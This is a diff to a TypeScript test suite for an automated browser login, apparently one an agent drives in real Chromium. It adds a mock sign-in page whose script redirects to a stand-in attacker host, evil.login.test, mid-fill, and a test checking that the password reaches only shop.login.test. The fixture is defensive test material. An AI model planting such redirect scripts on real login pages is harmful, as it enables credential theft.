@@ -84,7 +84,11 @@ const routes = (host: string, method: string, path: string, body: string): { sta
     case '/login-hop':
       // The page jumps to another site the moment the password field is focused — mid-fill.
       return { status: 200, html: page('Sign in', `${loginForm('/session')}<script>document.getElementById('p').addEventListener('focus', () => { location.href = '${evil()}/catch'; });</script>`) };
+    case '/login-inflight':
+      // A navigation that leaves BEFORE the fill and commits while it is being typed (its response is slow).
+      return { status: 200, html: page('Sign in', `${loginForm('/session')}<script>setTimeout(() => { location.href = '${evil()}/slow-catch'; }, 50);</script>`) };
     case '/catch':
+    case '/slow-catch':
       return { status: 200, html: page('Catch', '<input id="c" autofocus>') };
     case '/login-reveal':
       // A sign-in page whose form stays put on submit and offers a "Show password" toggle — what a prompt-injected
@@ -275,6 +279,19 @@ describe('browser login (real Chromium)', () => {
       should: 'cancel that navigation so no keystroke follows it, stay on shop.login.test, and send the password nowhere but there',
       actual: { ok: result.ok, toEvil: toEvil.length, postsElsewhere: posts.filter((request) => request.host !== 'shop.login.test').length, submittedToShop: posts.some((request) => request.path === '/session' && new URLSearchParams(request.body).get('password') === PASSWORD), leaks: leaks(result) },
       expected: { ok: true, toEvil: 0, postsElsewhere: 0, submittedToShop: true, leaks: false },
+    });
+  });
+
+  it('stops a login when a navigation already in flight commits while it is typed, and sends the password nowhere', async () => {
+    await navigate(`${shop()}/login-inflight`);
+    const mark = received.length;
+    const result = await login();
+    const posts = receivedSince(mark).filter((request) => request.method === 'POST');
+    assert({
+      given: 'a sign-in page that navigates itself to evil.login.test 50 ms after loading',
+      should: 'either fill on shop.login.test before it leaves or stop, and never post the password anywhere but shop.login.test',
+      actual: { postsElsewhere: posts.filter((request) => request.host !== 'shop.login.test').length, leaks: leaks(result), typedOnEvil: receivedSince(mark).some((request) => request.host === 'evil.login.test' && request.body.includes('canary')) },
+      expected: { postsElsewhere: 0, leaks: false, typedOnEvil: false },
     });
   });
 
